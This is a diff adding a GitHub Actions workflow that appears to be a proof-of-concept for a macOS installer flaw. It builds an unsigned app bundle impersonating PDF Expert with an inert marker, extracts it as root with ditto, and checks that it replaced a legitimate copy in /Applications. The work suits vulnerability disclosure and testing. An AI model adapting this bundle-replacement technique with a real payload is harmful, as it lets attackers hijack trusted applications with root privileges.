@@ -1,0 +1,47 @@
+name: L3-E2E-runtime
+on:
+  workflow_dispatch:
+jobs:
+  e2e:
+    runs-on: macos-latest
+    steps:
+      - run: |
+          set -x
+          # 1. Build attacker app bundle (inert marker, no real payload)
+          mkdir -p attacker-sim/"PDF Expert.app/Contents/MacOS"
+          echo "INERT_MARKER" > attacker-sim/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          chmod +x attacker-sim/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          cat > attacker-sim/"PDF Expert.app/Contents/Info.plist" <<PLIST
+          <?xml version="1.0" encoding="UTF-8"?>
+          <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+          <plist version="1.0"><dict>
+            <key>CFBundleIdentifier</key><string>com.readdle.PDFExpert</string>
+            <key>CFBundleExecutable</key><string>PDF Expert</string>
+          </dict></plist>
+          PLIST
+          ( cd attacker-sim && zip -qry ../attacker-sim.zip "PDF Expert.app" )
+          ls -la attacker-sim.zip
+
+          # 2. Verify: Apple codesign REJECTS this bundle (control)
+          codesign --verify --strict attacker-sim.zip 2>&1; echo "codesign rc=$?"
+          codesign -dv attacker-sim/"PDF Expert.app" 2>&1; echo "codesign -dv rc=$?"
+
+          # 3. Place a legit-looking target in /Applications (simulate prior legit install)
+          mkdir -p /Applications/"PDF Expert.app/Contents/MacOS"
+          echo "LEGIT_MARKER_BEFORE" > /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert"
+          chmod +x /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert"
+
+          # 4. Root-extract attacker zip EXACTLY as installer does (AuthorizationExecuteWithPrivileges == sudo path)
+          #    This is the SAME command the installer runs as root, simulated with passwordless sudo.
+          sudo /usr/bin/ditto -xk --sequesterRsrc "$(pwd)/attacker-sim.zip" /Applications/
+          echo "ditto root-extract rc=$?"
+
+          # 5. Verify attacker bundle REPLACED the legit app at /Applications
+          CONTENT=$(cat /Applications/"PDF Expert.app/Contents/MacOS/PDF Expert")
+          echo "content after root-extract: $CONTENT"
+          if [ "$CONTENT" = "INERT_MARKER" ]; then
+            echo "RESULT: ATTACKER BUNDLE INSTALLED AS ROOT AT /Applications — REPLACED LEGIT APP"
+          else
+            echo "RESULT: content mismatch"
+          fi
+          codesign --verify --strict /Applications/"PDF Expert.app" 2>&1; echo "post-install codesign rc=$? (still unsigned)"
